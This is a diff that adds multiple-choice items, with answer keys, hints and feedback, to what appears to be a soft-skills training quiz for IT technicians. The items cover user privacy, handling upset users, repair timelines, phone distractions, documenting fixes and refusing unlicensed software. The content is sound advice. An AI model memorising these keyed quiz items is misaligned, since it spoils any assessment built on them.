+    "where": "payroll spreadsheet",
+    "hint": "You'll often see private data. What you do with it matters.",
+    "explain": "Treat what you see as confidential: don't read, copy or discuss it. Ask the user to close it, or minimise it yourself with their permission.",
+    "notes": [
+     null,
+     "Reading private data you don't need breaks confidentiality.",
+     "That copies personal data where it doesn't belong.",
+     "Discussing it breaches their privacy."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "P-804: the user is upset and keeps interrupting. How do you respond?",
+    "options": [
+     "Stay calm, listen, and repeat the problem back to show you've understood",
+     "Tell them to stop interrupting",
+     "Argue that it isn't IT's fault",
+     "Ignore them and keep working"
+    ],
+    "answer": 0,
+    "where": "upset and keeps interrupting",
+    "hint": "Their frustration is with the problem, not with you.",
+    "explain": "Stay calm and don't take it personally. Listen without interrupting, then restate the problem in your own words. Feeling heard often settles the conversation.",
+    "notes": [
+     null,
+     "It escalates the situation.",
+     "Blame makes things worse, even if it's true.",
+     "They'll feel dismissed."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "P-805: the part arrives in two days. What do you tell the user?",
+    "options": [
+     "The timeline, what happens next, and any workaround meanwhile",
+     "Nothing until the part arrives",
+     "That it will be fixed today",
+     "Close the ticket and open a new one later"
+    ],
+    "answer": 0,
+    "where": "arrives in two days",
+    "hint": "People cope better with a delay they know about.",
+    "explain": "Set clear expectations: when the part arrives, when you'll fit it, and what they can do meanwhile (a loan laptop, say). Then keep them updated.",
+    "notes": [
+     null,
+     "Silence leaves them guessing and chasing.",
+     "Overpromising damages trust.",
+     "The issue isn't solved, so the ticket stays open."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "P-806: your personal phone rings mid-visit. What do you do?",
+    "options": [
+     "Let it go to voicemail and deal with it later",
+     "Answer it and chat briefly",
+     "Text back while the user talks",
+     "Step out for a few minutes"
+    ],
+    "answer": 0,
+    "where": "personal phone rings",
+    "hint": "The user's time comes first while you're with them.",
+    "explain": "Avoid distractions while you're with a user: no personal calls, texts or social media. Return the call afterwards.",
+    "notes": [
+     null,
+     "It tells the user they're not your priority.",
+     "They'll see you aren't listening.",
+     "That leaves them waiting for a personal matter."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "P-807: the fault looks fixed. What do you do before you go?",
+    "options": [
+     "Check with the user that it works for them, then record the fix in the ticket",
+     "Leave quietly so you don't disturb them",
+     "Close the ticket without notes",
+     "Tell them to call if it breaks again, and go"
+    ],
+    "answer": 0,
+    "where": "about to leave",
+    "hint": "Fixed for you isn't always fixed for them.",
+    "explain": "Confirm with the user that the problem is solved for them, then document what you found and did, so the next person can see it. Follow up later if needed.",
+    "notes": [
+     null,
+     "They don't know it's done, and it may not be.",
+     "Without notes, the next technician starts from scratch.",
+     "Confirm it first; it may not be solved."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "P-808: a user asks for an unlicensed copy, just this once. What do you do?",
+    "options": [
+     "Politely decline, explain the licensing policy, and point them to the request process",
+     "Install it, since it's only once",
+     "Install it and remove it later",
+     "Tell them where to download it themselves"
+    ],
+    "answer": 0,
+    "where": "unlicensed copy",
+    "hint": "Software licences are a legal matter, and policy applies every time.",
+    "explain": "Unlicensed software breaks the licence agreement and company policy, and can bring malware. Say no politely, explain why, and help them request a proper licence.",
+    "notes": [
+     null,
+     "Once is still a breach of the licence and policy.",
+     "It's still installed unlicensed in the meantime.",
+     "That's the same breach, just done by them."
+    ]
+   }
+  ]
  }
 ]
